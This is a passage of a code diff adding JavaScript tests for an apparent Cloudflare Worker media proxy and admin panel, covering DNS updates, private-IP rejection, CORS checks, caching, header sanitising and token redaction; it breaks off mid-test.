+  };
+  await withWorkerGlobals(
+    {
+      caches: { default: edgeCache },
+    },
+    async () => {
+      const response = await adminShell.renderAdminWarmResponse(
+        new Request("https://worker.test/admin/__warm", { method: "POST" }),
+        env,
+        { ok: true, missing: [] },
+        {},
+      );
+      assert.equal(response.status, 200);
+      const payload = await response.json();
+      assert.equal(payload.ok, true);
+      assert.equal(payload.warmedAssetCount, 1);
+      assert.equal(payload.failedAssetCount, 0);
+      assert.equal(requestedAssetPaths.length, 1);
+    },
+  );
+});
+
+test("saveDnsRecords returns full-zone counts and allRecords when includeAllRecords is true", async () => {
+  const zoneId = "zone123";
+  const allZoneRecords = [
+    { id: "r1", type: "A", name: "a.example.test", content: "1.1.1.1", proxied: false, ttl: 1 },
+    { id: "r2", type: "A", name: "b.example.test", content: "1.0.0.1", proxied: false, ttl: 1 },
+    { id: "r3", type: "TXT", name: "example.test", content: "v=spf1", proxied: false, ttl: 1 },
+  ];
+  const { kv } = createInMemoryKvStore({
+    [kernel.CONFIG_KEY]: {
+      cfZoneId: zoneId,
+      cfApiToken: "cf-tok-secret",
+    },
+  });
+  const env = {
+    ENI_KV: kv,
+    __CONFIG_CACHE_NAMESPACE: "dns-full-zone-return",
+  };
+  invalidateRuntimeConfigCache();
+  let updatedContent = "1.1.1.1";
+
+  try {
+    await withWorkerGlobals(
+      {
+        fetch: async (url, init = {}) => {
+          const method = String(init?.method || "GET").toUpperCase();
+          const urlText = String(url);
+          if (urlText.endsWith(`/zones/${zoneId}`) && method === "GET") {
+            return new Response(
+              JSON.stringify({ success: true, result: { id: zoneId, name: "example.test" } }),
+              { headers: { "Content-Type": "application/json" } },
+            );
+          }
+          if (urlText.includes(`/zones/${zoneId}/dns_records`) && method === "GET") {
+            const parsed = new URL(urlText);
+            const nameFilter = parsed.searchParams.get("name") || "";
+            const rows = allZoneRecords
+              .map((row) => (row.id === "r1" ? { ...row, content: updatedContent } : row))
+              .filter((row) => (!nameFilter ? true : row.name === nameFilter));
+            return new Response(
+              JSON.stringify({
+                success: true,
+                result: rows,
+                result_info: { page: 1, total_pages: 1 },
+              }),
+              { headers: { "Content-Type": "application/json" } },
+            );
+          }
+          if (urlText.includes(`/zones/${zoneId}/dns_records/r1`) && method === "PUT") {
+            const body = JSON.parse(String(init.body || "{}"));
+            updatedContent = body.content;
+            return new Response(
+              JSON.stringify({
+                success: true,
+                result: { ...allZoneRecords[0], content: updatedContent },
+              }),
+              { headers: { "Content-Type": "application/json" } },
+            );
+          }
+          throw new Error(`Unexpected fetch ${method} ${urlText}`);
+        },
+      },
+      async () => {
+        const res = await adminActions.saveDnsRecords(
+          {
+            host: "a.example.test",
+            mode: "a",
+            records: [{ type: "A", content: "8.8.8.8" }],
+            includeAllRecords: true,
+          },
+          {
+            env,
+            kv,
+            request: new Request("https://worker.test/admin", {
+              method: "POST",
+              headers: { "X-Admin-Confirm": "saveDnsRecords" },
+            }),
+          },
+        );
+        assert.equal(res.status, 200);
+        const payload = await res.json();
+        assert.equal(payload.totalRecords, 3);
+        assert.equal(payload.editableRecordCount, 2);
+        assert.equal(payload.allRecords.length, 2);
+        assert.equal(payload.records.length, 1);
+        assert.equal(payload.records[0].content, "8.8.8.8");
+      },
+    );
+  } finally {
+    invalidateRuntimeConfigCache();
+  }
+});
+
+test("reserved private IPv4 and IPv6 addresses are rejected across IP pool extraction helpers", () => {
+  for (const blockedIp of [
+    "127.0.0.1",
+    "10.0.0.1",
+    "192.168.1.5",
+    "172.16.5.4",
+    "169.254.1.2",
+    "100.64.0.1",
+    "::1",
+    "fc00::1",
+    "fd12:3456:789a::1",
+    "fe80::1",
+  ]) {
+    assert.equal(isReservedOrPrivateIpAddress(blockedIp), true, `${blockedIp} must be blocked`);
+  }
+  for (const publicIp of ["1.1.1.1", "8.8.8.8", "2606:4700:4700::1111"]) {
+    assert.equal(isReservedOrPrivateIpAddress(publicIp), false, `${publicIp} should be allowed`);
+  }
+  const textItems = extractIpListFromText(
+    "10.0.0.1 192.168.1.1 ::1 fe80::1 1.1.1.1 2606:4700:4700::1111",
+  );
+  assert.deepEqual(
+    textItems.map((item) => item.ip),
+    ["1.1.1.1", "2606:4700:4700::1111"],
+  );
+  const htmlItems = extractStructuredDnsIpCandidatesFromCarrierHtml(
+    "<tr><td>1</td><td>电信</td><td>127.0.0.1</td></tr><tr><td>2</td><td>移动</td><td>fd00::1</td></tr><tr><td>3</td><td>联通</td><td>8.8.8.8</td></tr>",
+  );
+  assert.deepEqual(
+    htmlItems.map((item) => item.ip),
+    ["8.8.8.8"],
+  );
+});
+
+test("purgeCache, testTmdbCredential, and GraphQL analytics pass bounded signals and $variables", async () => {
+  const { kv } = createInMemoryKvStore({
+    [kernel.CONFIG_KEY]: {
+      cfZoneId: "zone-abc",
+      cfApiToken: "cf-secret-tok",
+    },
+  });
+  const env = {
+    ENI_KV: kv,
+    __CONFIG_CACHE_NAMESPACE: "bounded-http-and-graphql",
+  };
+  invalidateRuntimeConfigCache();
+  const capturedCalls = [];
+
+  try {
+    await withWorkerGlobals(
+      {
+        fetch: async (url, init = {}) => {
+          capturedCalls.push({ url: String(url), init });
+          if (String(url).includes("/purge_cache")) {
+            return new Response(JSON.stringify({ success: true }), {
+              headers: { "Content-Type": "application/json" },
+            });
+          }
+          if (String(url).includes("api.themoviedb.org")) {
+            return new Response(JSON.stringify({ title: "Blade Runner" }), {
+              headers: { "Content-Type": "application/json" },
+            });
+          }
+          if (String(url).includes("/graphql")) {
+            return new Response(
+              JSON.stringify({
+                data: {
+                  viewer: {
+                    accounts: [
+                      {
+                        workersInvocationsAdaptive: [],
+                        kvOperationsAdaptiveGroups: [],
+                        kvStorageAdaptiveGroups: [],
+                        d1AnalyticsAdaptiveGroups: [],
+                        d1QueriesAdaptiveGroups: [],
+                        d1StorageAdaptiveGroups: [],
+                      },
+                    ],
+                  },
+                },
+              }),
+              { headers: { "Content-Type": "application/json" } },
+            );
+          }
+          if (String(url).includes("/accounts/")) {
+            return new Response(
+              JSON.stringify({ success: true, result: { default_usage_model: "bundled" } }),
+              {
+                headers: { "Content-Type": "application/json" },
+              },
+            );
+          }
+          throw new Error(`Unexpected fetch ${url}`);
+        },
+      },
+      async () => {
+        const purgeRes = await adminActions.purgeCache(
+          {},
+          {
+            env,
+            kv,
+            request: new Request("https://worker.test/admin", {
+              method: "POST",
+              headers: { "X-Admin-Confirm": "purgeCache" },
+            }),
+          },
+        );
+        assert.equal(purgeRes.status, 200);
+        const purgeCall = capturedCalls.find((c) => c.url.includes("/purge_cache"));
+        assert.ok(purgeCall?.init?.signal, "purgeCache must pass AbortSignal timeout");
+
+        const tmdbRes = await adminActions.testTmdbCredential({ readToken: "tmdb-tok" });
+        assert.equal(tmdbRes.status, 200);
+        const tmdbCall = capturedCalls.find((c) => c.url.includes("api.themoviedb.org"));
+        assert.ok(tmdbCall?.init?.signal, "testTmdbCredential must pass AbortSignal timeout");
+
+        await testPlatform.d1
+          .getCloudflareRuntimeQuotaStatus(
+            { DB: null, ENI_KV: kv },
+            {
+              forceRefresh: true,
+              config: {
+                cfAccountId: "acc-1",
+                cfApiToken: "cf-secret-tok",
+                cfKvNamespaceId: "ns-1",
+              },
+            },
+          )
+          .catch(() => null);
+        const graphqlCall = capturedCalls.find((c) => c.url.includes("/graphql"));
+        assert.ok(graphqlCall, "GraphQL endpoint must be queried");
+        const graphqlBody = JSON.parse(String(graphqlCall.init?.body || "{}"));
+        assert.equal(typeof graphqlBody.query, "string");
+        assert.match(graphqlBody.query, /\$accountTag/);
+        assert.equal(graphqlBody.variables?.accountTag, "acc-1");
+      },
+    );
+  } finally {
+    invalidateRuntimeConfigCache();
+  }
+});
+
+test("admin CORS rejects untrusted cross-origin preflight and omits wildcard or proxy X-Emby headers", async () => {
+  const { kv } = createInMemoryKvStore({
+    [kernel.CONFIG_KEY]: { corsOrigins: "https://proxy-only.example" },
+  });
+  const env = {
+    ADMIN_PATH: "/admin",
+    ADMIN_PASS: "pass",
+    JWT_SECRET: "secret",
+    ADMIN_CORS_ORIGINS: "https://allowed.example",
+    ENI_KV: kv,
+    __CONFIG_CACHE_NAMESPACE: "admin-cors-hygiene",
+  };
+  invalidateRuntimeConfigCache();
+
+  try {
+    const blockedOptions = await workerHandler.fetch(
+      new Request("https://worker.test/admin", {
+        method: "OPTIONS",
+        headers: { Origin: "https://evil.example" },
+      }),
+      env,
+      { waitUntil() {} },
+    );
+    assert.equal(blockedOptions.status, 403);
+    assert.equal(blockedOptions.headers.get("Access-Control-Allow-Origin"), null);
+    assert.equal(blockedOptions.headers.has("X-Emby-Error"), false);
+
+    // Proxy corsOrigins must NOT grant admin cross-origin access.
+    const proxyOriginOptions = await workerHandler.fetch(
+      new Request("https://worker.test/admin", {
+        method: "OPTIONS",
+        headers: { Origin: "https://proxy-only.example" },
+      }),
+      env,
+      { waitUntil() {} },
+    );
+    assert.equal(proxyOriginOptions.status, 403);
+
+    const allowedOptions = await workerHandler.fetch(
+      new Request("https://worker.test/admin", {
+        method: "OPTIONS",
+        headers: { Origin: "https://allowed.example" },
+      }),
+      env,
+      { waitUntil() {} },
+    );
+    assert.equal(allowedOptions.status, 204);
+    assert.equal(
+      allowedOptions.headers.get("Access-Control-Allow-Origin"),
+      "https://allowed.example",
+    );
+    assert.match(allowedOptions.headers.get("Vary") || "", /Origin/);
+
+    const postUnauthorized = await workerHandler.fetch(
+      new Request("https://worker.test/admin", {
+        method: "POST",
+        headers: {
+          "Content-Type": "application/json",
+          Origin: "https://worker.test",
+        },
+        body: JSON.stringify({ action: "getStats" }),
+      }),
+      env,
+      { waitUntil() {} },
+    );
+    assert.equal(postUnauthorized.status, 401);
+    assert.notEqual(postUnauthorized.headers.get("Access-Control-Allow-Origin"), "*");
+    for (const name of postUnauthorized.headers.keys()) {
+      assert.equal(name.toLowerCase().startsWith("x-emby-"), false, `leaked proxy header ${name}`);
+    }
+  } finally {
+    invalidateRuntimeConfigCache();
+  }
+});
+
+test("template minifier compacts HTML/CSS while keeping login scripts valid", async () => {
+  const res = await renderAdminLoginPage(
+    new Request("https://worker.test/admin/login"),
+    { ADMIN_PATH: "/admin" },
+    { ok: true, missing: [] },
+  );
+  const html = await res.text();
+  const minified = minifyInlineHtmlTemplateFragment(html);
+  assert.ok(minified.length < html.length, "template minifier must shrink degraded HTML size");
+  const scriptMatch = minified.match(/<script>\s*(const ADMIN_LOGIN_RUNTIME[\s\S]*?)<\/script>/);
+  assert.ok(scriptMatch?.[1], "minified login HTML must preserve runtime script");
+  assert.doesNotThrow(() => new Function(scriptMatch[1]));
+});
+
+test("workerHandler routes playback-critical requests through NodeProxyFacade hot snapshot cold miss and hit", async () => {
+  const nodeEntity = {
+    name: "alpha",
+    target: "https://origin.example:443",
+    lines: [{ id: "line-1", name: "Primary", target: "https://origin.example:443" }],
+    activeLineId: "line-1",
+    entryMode: "kv_route",
+    secret: "",
+    headers: {},
+    tags: [],
+    tag: "",
+    remark: "",
+    tagColor: "",
+    remarkColor: "",
+    displayName: "",
+    tmdbAggregationEnabled: false,
+    hostPrefixCnameTarget: "",
+    playbackInfoMode: "inherit",
+    mediaAuthMode: "auto",
+    realClientIpMode: "inherit",
+    hedgeProbePath: "",
+    mainVideoStreamMode: "inherit",
+    routingDecisionMode: "inherit",
+    schemaVersion: 6,
+  };
+  const normalizedAlpha = kernel.normalizeNode("alpha", nodeEntity, {
+    migrateLegacyFields: false,
+  }).data;
+  const alphaSummary = kernel.buildNodeSummary("alpha", normalizedAlpha).summary;
+  const { kv } = createInMemoryKvStore({
+    [kernel.CONFIG_KEY]: { rateLimitRpm: 0, logEnabled: false },
+    [kernel.NODES_INDEX_META_KEY]: kernel.buildNodesIndexMeta(["alpha"], [alphaSummary]),
+    [kernel.NODES_SUMMARY_INDEX_KEY]: [alphaSummary],
+    [`${kernel.PREFIX}alpha`]: nodeEntity,
+  });
+  let nodeKvReadCount = 0;
+  const baseGet = kv.get.bind(kv);
+  kv.get = async (key, options = {}) => {
+    if (key === `${kernel.PREFIX}alpha`) nodeKvReadCount += 1;
+    return baseGet(key, options);
+  };
+  const env = {
+    ENI_KV: kv,
+    __CONFIG_CACHE_NAMESPACE: "node-proxy-playback-hot-snapshot",
+  };
+  invalidateRuntimeConfigCache();
+  getNodeBindingCacheState(kv).NodeCache.clear();
+  getNodeBindingCacheState(kv).PlaybackRouteHotCache.clear();
+
+  try {
+    await withWorkerGlobals(
+      {
+        fetch: async (url) => {
+          const urlText = String(url);
+          if (urlText.includes("PlaybackInfo")) {
+            return new Response(
+              JSON.stringify({
+                MediaSources: [
+                  { Id: "ms-1", SupportsDirectPlay: true, SupportsDirectStream: true },
+                ],
+              }),
+              {
+                status: 200,
+                headers: { "Content-Type": "application/json" },
+              },
+            );
+          }
+          if (urlText.includes("/Videos/1/stream")) {
+            return new Response("video-bytes", {
+              status: 200,
+              headers: { "Content-Type": "video/mp4" },
+            });
+          }
+          throw new Error(`Unexpected upstream fetch ${urlText}`);
+        },
+      },
+      async () => {
+        // Cold playback-critical request loads node once and primes PlaybackRouteHotCache via primePlaybackRouteHotSnapshot.
+        const coldRes = await workerHandler.fetch(
+          new Request("https://worker.test/alpha/emby/Items/item-1/PlaybackInfo"),
+          env,
+          { waitUntil() {} },
+        );
+        assert.equal(coldRes.status, 200);
+        assert.equal(nodeKvReadCount, 1);
+        assert.equal(getNodeBindingCacheState(kv).PlaybackRouteHotCache.has("alpha"), true);
+
+        // Drop NodeCache so only PlaybackRouteHotCache remains, proving getVerifiedPlaybackRouteHotSnapshot serves the hot path with 0 extra KV reads.
+        getNodeBindingCacheState(kv).NodeCache.clear();
+        const hotRes = await workerHandler.fetch(
+          new Request("https://worker.test/alpha/emby/Videos/1/stream"),
+          env,
+          { waitUntil() {} },
+        );
+        assert.equal(hotRes.status, 200);
+        assert.equal(await hotRes.text(), "video-bytes");
+        assert.equal(nodeKvReadCount, 1);
+      },
+    );
+  } finally {
+    getNodeBindingCacheState(kv).NodeCache.clear();
+    getNodeBindingCacheState(kv).PlaybackRouteHotCache.clear();
+    invalidateRuntimeConfigCache();
+  }
+});
+
+test("hashStableText64 matches UTF-8 BigInt FNV-1a 64 and hashPlaybackSessionFingerprint", () => {
+  const encoder = new TextEncoder();
+  const reference = (input = "") => {
+    const bytes = encoder.encode(String(input || ""));
+    let hash = 0xcbf29ce484222325n;
+    const prime = 0x100000001b3n;
+    for (const byte of bytes) {
+      hash ^= BigInt(byte);
+      hash = BigInt.asUintN(64, hash * prime);
+    }
+    return hash.toString(16).padStart(16, "0");
+  };
+  let seed = 0x12345678;
+  const nextRand = () => {
+    seed = (Math.imul(seed, 1664525) + 1013904223) >>> 0;
+    return seed / 0x100000000;
+  };
+  const samples = ["", "a", "abc", "api_key=secret", "中文测试", "🦄", "x".repeat(512)];
+  for (let index = 0; index < 200; index += 1) {
+    let sample = "";
+    const length = Math.floor(nextRand() * 40);
+    for (let cursor = 0; cursor < length; cursor += 1)
+      sample += String.fromCharCode(Math.floor(nextRand() * 65536));
+    samples.push(sample);
+  }
+  for (const sample of samples) {
+    assert.equal(hashStableText64(sample), reference(sample));
+    assert.equal(hashPlaybackSessionFingerprint(sample), hashStableText64(sample));
+  }
+  assert.match(hashStableText64("abc"), /^[a-f0-9]{16}$/);
+});
+
+test("normalizeNodeNameList splits newlines without mangling r/n characters", () => {
+  assert.deepEqual(
+    normalizeNodeNameList("main-node, backup-node\r\nthird;fourth|fifth，sixth；seventh"),
+    ["main-node", "backup-node", "third", "fourth", "fifth", "sixth", "seventh"],
+  );
+  assert.deepEqual(normalizeNodeNameList("alpha\nMAIN-NODE\nalpha"), ["alpha", "MAIN-NODE"]);
+});
+
+test("isForbiddenRuntimeAsset fails closed on malformed percent-encoding", () => {
+  assert.equal(isForbiddenRuntimeAsset("https://cdn.jsdelivr.net/gh/foo/bar@%ZZ/a.js"), true);
+});
+
+test("PlaybackInfo cache keeps its byte bound while evicting oldest entries", () => {
+  const entries = new Map();
+  const store = new PlaybackInfoCacheStore({
+    entries,
+    now: () => 1_000,
+    maxEntries: 8,
+    maxEntryBytes: 4_096,
+    maxTotalBytes: 250,
+  });
+  const write = (key, padding) => {
+    const bodyText = JSON.stringify({ MediaSources: [], pad: "x".repeat(padding) });
+    const representation = createPlaybackInfoRepresentation({
+      response: new Response(bodyText, { headers: { "Content-Type": "application/json" } }),
+      bodyText,
+      bodyBytes: Buffer.byteLength(bodyText),
+      payload: { MediaSources: [] },
+    });
+    assert.ok(representation);
+    assert.equal(store.set(key, representation, { ttlMs: 60_000 }), true);
+  };
+  for (const key of ["k1", "k2", "k3", "k4"]) write(key, 60);
+
+  const sumBytes = () => [...entries.values()].reduce((total, entry) => total + entry.bodyBytes, 0);
+  assert.equal(store.totalBytes, sumBytes());
+  assert.ok(store.totalBytes <= 250, `totalBytes ${store.totalBytes} must stay bounded`);
+  assert.ok(entries.size < 4, "the oldest entry must be evicted by the byte bound");
+  assert.equal(entries.has("k4"), true, "the newest entry must survive");
+
+  // Replacing an existing key must not double count its bytes.
+  write("k4", 60);
+  assert.equal(store.totalBytes, sumBytes());
+  assert.ok(store.totalBytes <= 250);
+
+  // Lazy expiry in get() must return the accounting to zero.
+  store.now = () => 1_000 + 60_001;
+  for (const key of entries.keys()) assert.equal(store.get(key), null);
+  assert.equal(entries.size, 0);
+  assert.equal(store.totalBytes, 0);
+});
+
+test("buildPlaybackInfoCacheKey partitions custom private auth headers and keeps keys compact", () => {
+  const makeExecution = (headers, bodyText = "") => ({
+    requestTraits: { isPlaybackInfoRequest: true },
+    playbackInfoCacheEnabled: true,
+    playbackInfoCacheTtlSec: 60,
+    requestMethod: bodyText ? "POST" : "GET",
+    nodeName: "alpha",
+    nodeDerivedCacheRevision: "rev-1",
+    effectivePlaybackInfoMode: "passthrough",
+    playbackInfoRewriteUrlMode: "relative",
+    proxyPath: "/Items/1/PlaybackInfo",
+    requestUrl: new URL("https://worker.test/alpha/Items/1/PlaybackInfo"),
+    request: new Request("https://worker.test/alpha/Items/1/PlaybackInfo", { headers }),
+  });
+  const keyA = proxyService.buildPlaybackInfoCacheKey(
+    makeExecution({ "X-Api-Key": "secret-user-a-token" }),
+  );
+  const keyB = proxyService.buildPlaybackInfoCacheKey(
+    makeExecution({ "X-Api-Key": "secret-user-b-token" }),
+  );
+  const keyDeviceA = proxyService.buildPlaybackInfoCacheKey(
+    makeExecution({ "X-MediaBrowser-Device-Id": "device-a" }),
+  );
+  const keyDeviceB = proxyService.buildPlaybackInfoCacheKey(
+    makeExecution({ "X-MediaBrowser-Device-Id": "device-b" }),
+  );
+  const largeBody = JSON.stringify({ DeviceProfile: { pad: "x".repeat(65_536) } });
+  const keyLarge = proxyService.buildPlaybackInfoCacheKey(
+    makeExecution({ Authorization: "Bearer super-secret-token" }),
+    { preparedBodyMode: "buffered", preparedBodyText: largeBody },
+  );
+  assert.notEqual(keyA, keyB);
+  assert.notEqual(keyDeviceA, keyDeviceB);
+  assert.doesNotMatch(keyA, /secret-user-a-token/);
+  assert.doesNotMatch(keyLarge, /super-secret-token|xxxxx/);
+  assert.ok(keyLarge.length < 256, `expected compact cache key, got ${keyLarge.length}`);
+});
+
+test("buildPlaybackInfoCacheKey normalizes query params, strips secret query tokens, and reuses request objects", async () => {
+  const makeExecution = (search, headers = {}) => {
+    const requestUrl = new URL(`https://worker.test/alpha/Items/1/PlaybackInfo${search}`);
+    return {
+      requestTraits: { isPlaybackInfoRequest: true },
+      playbackInfoCacheEnabled: true,
+      playbackInfoCacheTtlSec: 60,
+      requestMethod: "GET",
+      nodeName: "alpha",
+      nodeDerivedCacheRevision: "rev-1",
+      effectivePlaybackInfoMode: "passthrough",
+      playbackInfoRewriteUrlMode: "",
+      proxyPath: "/Items/1/PlaybackInfo",
+      requestUrl,
+      request: new Request(requestUrl.toString(), { headers }),
+    };
+  };
+
+  const keyOrderA = proxyService.buildPlaybackInfoCacheKey(
+    makeExecution("?MediaSourceId=ms1&api_key=super-secret-query-token&Foo=bar"),
+  );
+  const keyOrderB = proxyService.buildPlaybackInfoCacheKey(
+    makeExecution("?Foo=bar&api_key=super-secret-query-token&MediaSourceId=ms1"),
+  );
+  const keyDifferentToken = proxyService.buildPlaybackInfoCacheKey(
+    makeExecution("?MediaSourceId=ms1&api_key=other-secret-query-token&Foo=bar"),
+  );
+  const keyDifferentParam = proxyService.buildPlaybackInfoCacheKey(
+    makeExecution("?MediaSourceId=ms2&api_key=super-secret-query-token&Foo=bar"),
+  );
+  assert.equal(keyOrderA, keyOrderB);
+  assert.doesNotMatch(keyOrderA, /super-secret-query-token/);
+  assert.notEqual(keyOrderA, keyDifferentToken);
+  assert.notEqual(keyOrderA, keyDifferentParam);
+
+  const OriginalRequest = globalThis.Request;
+  let constructedRequests = 0;
+  globalThis.Request = new Proxy(OriginalRequest, {
+    construct(target, args, newTarget) {
+      constructedRequests += 1;
+      return Reflect.construct(target, args, newTarget);
+    },
+  });
+  try {
+    const reusableExecution = makeExecution("?MediaSourceId=ms1");
+    constructedRequests = 0;
+    proxyService.buildPlaybackInfoAuthSignature(reusableExecution);
+    assert.equal(
+      constructedRequests,
+      0,
+      "matching execution.request must be reused so WeakMap memo hits",
+    );
+
+    const overriddenExecution = makeExecution("?MediaSourceId=ms1");
+    const transportWithHeaders = {
+      newHeaders: new Headers({ "X-Emby-Token": "override-token" }),
+    };
+    const sigBase = proxyService.buildPlaybackInfoAuthSignature(overriddenExecution);
+    const sigOverride = proxyService.buildPlaybackInfoAuthSignature(
+      overriddenExecution,
+      transportWithHeaders,
+    );
+    assert.notEqual(sigBase, sigOverride);
+    assert.ok(constructedRequests >= 1, "overridden transport.newHeaders must still be inspected");
+  } finally {
+    globalThis.Request = OriginalRequest;
+  }
+
+  const originalStore = proxyService.storePlaybackInfoResponseCache;
+  let receivedTransport = undefined;
+  const fakeTransport = {
+    newHeaders: new Headers(),
+    preparedBodyMode: "buffered",
+    preparedBodyText: '{"MediaSourceId":"ms1"}',
+  };
+  proxyService.storePlaybackInfoResponseCache = async (_execution, _response, transport) => {
+    receivedTransport = transport;
+    return false;
+  };
+  try {
+    const execution = {
+      ...makeExecution("?MediaSourceId=ms1"),
+      requestMethod: "POST",
+      dynamicCors: {},
+      finalOrigin: "*",
+      currentConfig: { logEnabled: false },
+      startTime: Date.now(),
+    };
+    await proxyService.buildSuccessResponse(
+      execution,
+      {},
+      {
+        response: new Response(JSON.stringify({ MediaSources: [] }), {
+          status: 200,
+          headers: { "Content-Type": "application/json" },
+        }),
+        finalUrl: new URL("https://origin.test/Items/1/PlaybackInfo"),
+        activeTargetBase: new URL("https://origin.test"),
+      },
+      fakeTransport,
+    );
+    assert.equal(receivedTransport, fakeTransport);
+  } finally {
+    proxyService.storePlaybackInfoResponseCache = originalStore;
+  }
+});
+
+test("buildProxyRequestState strips spoofed proxy IP headers in full mode while keeping CDN-Loop", async () => {
+  const request = new Request("https://worker.test/alpha/Items", {
+    headers: {
+      "True-Client-IP": "1.2.3.4",
+      "Client-IP": "5.6.7.8",
+      "CDN-Loop": "cloudflare; loops=1",
+    },
+  });
+  const state = await proxyService.buildProxyRequestState(
+    request,
+    { headers: {}, realClientIpMode: "forward" },
+    "/Items",
+    new URL(request.url),
+    "203.0.113.10",
+    { isWsUpgrade: false, isBigStream: false },
+    false,
+    [createTargetRecord("https://origin.example")],
+    { effectiveRealClientIpMode: "forward" },
+  );
+  assert.equal(state.newHeaders.get("True-Client-IP"), null);
+  assert.equal(state.newHeaders.get("Client-IP"), null);
+  assert.equal(state.newHeaders.get("CDN-Loop"), "cloudflare; loops=1");
+  assert.equal(state.newHeaders.get("X-Real-IP"), "203.0.113.10");
+  assert.equal(state.newHeaders.get("X-Forwarded-For"), "203.0.113.10");
+});
+
+test("createDnsRecord rejects recordId and updateDnsRecord enforces matching confirm header", async () => {
+  const createResp = await adminActions.createDnsRecord(
+    { recordId: "rec-1", host: "a.example.com", type: "A", content: "1.1.1.1" },
+    {
+      env: {},
+      kv: null,
+      request: new Request("https://worker.test/admin", {
+        method: "POST",
+        headers: { "X-Admin-Confirm": "createDnsRecord" },
+      }),
+    },
+  );
+  assert.equal(createResp.status, 400);
+
+  const updateResp = await adminActions.updateDnsRecord(
+    { recordId: "rec-1", host: "a.example.com", type: "A", content: "1.1.1.1" },
+    {
+      env: {},
+      kv: null,
+      request: new Request("https://worker.test/admin", {
+        method: "POST",
+        headers: { "X-Admin-Confirm": "createDnsRecord" },
+      }),
+    },
+  );
+  assert.equal(updateResp.status, 428);
+});
+
+test("deleteDnsIpPoolItems fails closed with 503 when D1 is unavailable", async () => {
+  const response = await adminActions.deleteDnsIpPoolItems(
+    { target: "items", ips: ["1.1.1.1"] },
+    { env: {}, kv: null, db: null },
+  );
+  assert.equal(response.status, 503);
+  const body = await response.json();
+  assert.equal(body.error?.code, "DB_NOT_CONFIGURED");
+});
+
+test("testTelegram rejects malformed tokens and scrubs URL tokens without mangling words", async () => {
+  const badResp = await adminActions.testTelegram({
+    tgBotToken: "123:abc/getMe?",
+    tgChatId: "12345",
+  });
+  assert.equal(badResp.status, 400);
+  const badBody = await badResp.json();
+  assert.match(badBody.error?.message || "", /格式无效/);
+
+  const originalFetch = globalThis.fetch;
+  const fakeToken = ["123456789", "A".repeat(35)].join(":");
+  globalThis.fetch = async () => {
+    throw new Error(`both bottom failed https://api.telegram.org/bot${fakeToken}/sendMessage`);
+  };
+  try {
+    const resp = await adminActions.testTelegram({
+      tgBotToken: fakeToken,
+      tgChatId: "12345",
+    });
+    assert.equal(resp.status, 400);
+    const body = await resp.json();
+    assert.doesNotMatch(body.error?.message || "", new RegExp(fakeToken));
+    assert.match(
+      body.error?.message || "",
+      /both bottom failed https:\/\/api\.telegram\.org\/bot\[REDACTED\]\/sendMessage/,
+    );
+  } finally {
+    globalThis.fetch = originalFetch;
+  }
+});
+
+test("PlaybackInfoCacheStore dropEntry keeps totalBytes consistent after external cleanup", () => {
+  const envScope = {};
+  const envState = getExecutionBindingCacheState(envScope);
+  envState.PlaybackInfoResponseCache.clear();
+  const makeRep = (pad) => {
+    const bodyText = JSON.stringify({ MediaSources: [], pad: "y".repeat(pad) });
+    return createPlaybackInfoRepresentation({
+      response: new Response(bodyText, { headers: { "Content-Type": "application/json" } }),
+      bodyText,
+      bodyBytes: Buffer.byteLength(bodyText),
+      payload: { MediaSources: [] },
+    });
+  };
+  const store = new PlaybackInfoCacheStore({
+    entries: envState.PlaybackInfoResponseCache,
+    now: () => 1_000,
+    maxEntries: 8,
+    maxEntryBytes: 4_096,
+    maxTotalBytes: 250,
+  });
+  for (const key of ["a", "b", "c"])
+    assert.equal(store.set(key, makeRep(40), { ttlMs: 60_000 }), true);
+  store.dropEntry("a");
+  store.dropEntry("b");
+  const expectedAfterDrop = [...envState.PlaybackInfoResponseCache.values()].reduce(
+    (sum, item) => sum + item.bodyBytes,
+    0,
+  );
+  assert.equal(store.totalBytes, expectedAfterDrop);
+  assert.equal(store.set("d", makeRep(60), { ttlMs: 60_000 }), true);
+  assert.equal(envState.PlaybackInfoResponseCache.has("c"), true);
+  assert.equal(envState.PlaybackInfoResponseCache.has("d"), true);
+});
+
+test("cross-origin redirect hop strips If-Range while preserving Range", async () => {
+  const request = new Request("https://worker.test/node/secret/Videos/1/stream.mp4", {
+    headers: { Range: "bytes=1024-2047", "If-Range": '"origin-a-etag"' },
+  });
+  const requestTraits = {
+    isBigStream: true,
+    rangeHeader: "bytes=1024-2047",
+    ifRangeHeader: '"origin-a-etag"',
+    canStripAuthOnProtocolFallback: false,
+  };
+  const buildFetchOptions = proxyService.createBuildFetchOptions(
+    { request, requestMethod: "GET", requestTraits, protocolFallback: false },
+    {
+      newHeaders: new Headers(request.headers),
+      adminCustomHeaders: new Set(),
+      preparedBody: null,
+      preparedBodyMode: "none",
+    },
+  );
+  const originalPerformUpstreamFetch = proxyService.performUpstreamFetch;
+  const originalFetchAbsoluteWithRetryLoop = proxyService.fetchAbsoluteWithRetryLoop;
+  const captured = [];
+  const primaryTarget = createTargetRecord("https://origin-a.test");
+  proxyService.performUpstreamFetch = async () => ({
+    response: new Response(null, {
+      status: 302,
+      headers: { Location: "https://cdn-b.test/media/video.mp4" },
+    }),
+    finalUrl: new URL("https://origin-a.test/Videos/1/stream.mp4"),
+    targetRecord: primaryTarget,
+    releaseFetchController() {},
+  });
+  proxyService.fetchAbsoluteWithRetryLoop = async (state) => {
+    const built = await state.buildFetchOptions(state.absoluteUrl, state.fetchOptions);
+    captured.push({
+      url: state.absoluteUrl.toString(),
+      range: built.headers.get("Range"),
+      ifRange: built.headers.get("If-Range"),
+      stripRangeValidator: state.fetchOptions.stripRangeValidator === true,
+    });
+    return {
+      response: new Response("partial", {
+        status: 206,
+        headers: { "Content-Range": "bytes 1024-2047/4096" },
+      }),
+      finalUrl: state.absoluteUrl,
+      releaseFetchController() {},
+    };
+  };
+  try {
+    const result = await proxyService.executeUpstreamFlow(
+      {
+        request,
+        requestUrl: new URL(request.url),
+        requestMethod: "GET",
+        proxyPath: "/Videos/1/stream.mp4",
+        requestTraits,
+        node: { target: "https://origin-a.test", mainVideoStreamMode: "proxy" },
+        currentConfig: {},
+        nodeName: "node-a",
+        nodeKey: "secret",
+        linkVariant: "main",
+        entryMode: "path",
+        forceWorkerProxy: true,
+        forceWorkerProxyReason: "test",
+        routingDecisionMode: "simple",
+        protocolFallback: false,
+        upstreamTimeoutMs: 8000,
+        upstreamRetryAttempts: 0,
+        requestLifecycle: null,
+        effectiveMediaAuthMode: "auto",
+        dynamicCors: {},
+      },
+      {
+        newHeaders: new Headers(request.headers),
+        adminCustomHeaders: new Set(),
+        preparedBody: null,
+        preparedBodyMode: "none",
